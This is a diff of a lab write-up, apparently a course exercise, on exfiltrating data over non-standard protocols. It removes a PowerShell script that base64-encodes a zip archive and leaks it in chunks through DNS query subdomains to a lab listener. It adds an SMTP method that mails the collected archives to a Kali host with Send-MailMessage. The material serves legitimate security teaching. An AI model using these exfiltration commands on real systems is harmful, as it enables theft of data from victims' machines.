@@ -246,6 +246,7 @@ https://github.com/user-attachments/assets/e086b57d-f137-43eb-98a9-56611279a4f2
 
 # Task 4: Non-Standard Protocol Exfiltration
 ### To make unzipping the files easier, I wrote a script to unzip all zip files into the desired folders:
+* This is not necessary, but I found it useful.
 ```
 #!/bin/bash
 unzip enum_out_7z.zip -d /home/champuser/Desktop/7z_output/
@@ -254,37 +255,18 @@ cabextract enum_output.cab -d /home/champuser/Desktop/cab_output/
 tar -xzvf enum_out.tar.gz -C /home/champuser/Desktop/tar_output/
 ```
 
-## DNS
-### DNS exfiltration works by encoding file data into DNS query subdomains. The data rides inside legitimate-looking DNS traffic.
-**To make this easier, we are going to compress the zip archive:**
-```
-Compress-Archive -Path "C:\temp\archives\*" -DestinationPath "C:\temp\all_files.zip"
-```
+## SMTP
+### Attackers use SMTP as a vehicle to exfiltrate data that has already been collected, or as an initial access vector to drop malware that will later steal files.
 
-**Start dnschef:**
+Install and start a SMTP server:
 ```
-sudo dnschef --fakeip=10.0.17.39 --interface=0.0.0.0 -q
-
-# in a second terminal, capture DNS traffic with tcpdump
-sudo tcpdump -i any udp port 53 -w ~/Desktop/dns_exfil.pcap -v
+sudo apt install python3-aiosmtpd -y
+python3 -m aiosmtpd -n -l 0.0.0.0:25
 ```
-On Windows, encode and send as DNS chunks
+On Windows, send the attachments using Powershell's Send-MailMessage<br>
+* You Can run as a one-liner, or you can save it as a `.ps1` file for clarity and reuseability. I did the latter and saved it as `smtp_exfil.ps1`.
 ```
-$file = "C:\temp\all_files.zip"
-$bytes = [IO.File]::ReadAllBytes($file)
-$b64 = [Convert]::ToBase64String($bytes)
-$chunks = $b64 -split '(.{40})' | Where-Object { $_ }
-$i = 0
-foreach ($chunk in $chunks) {
-    Resolve-DnsName "$i.$chunk.exfil.10.0.17.39" -ErrorAction SilentlyContinue
-    $i++
-    Start-Sleep -Milliseconds 100
-}
-Write-Host "Done. Sent $i chunks."
-```
-On Kali, capture everything:
-```
-sudo tcpdump -i any udp port 53 -w ~/Desktop/dns_exfil_all.pcap -v
+Send-MailMessage -From "champuser@lab.local" -To "kali@lab.local" -Subject "Exfiltrated Archives" -Body "All files attached" -Attachments "C:\temp\archives\enum_out.tar.gz","C:\temp\archives\enum_out_7z.zip","C:\temp\archives\enum_output_pscompress.zip","C:\temp\archives\enum_output.cab" -SmtpServer 10.0.17.39 -Port 25
 ```
 
 ### Demo Video
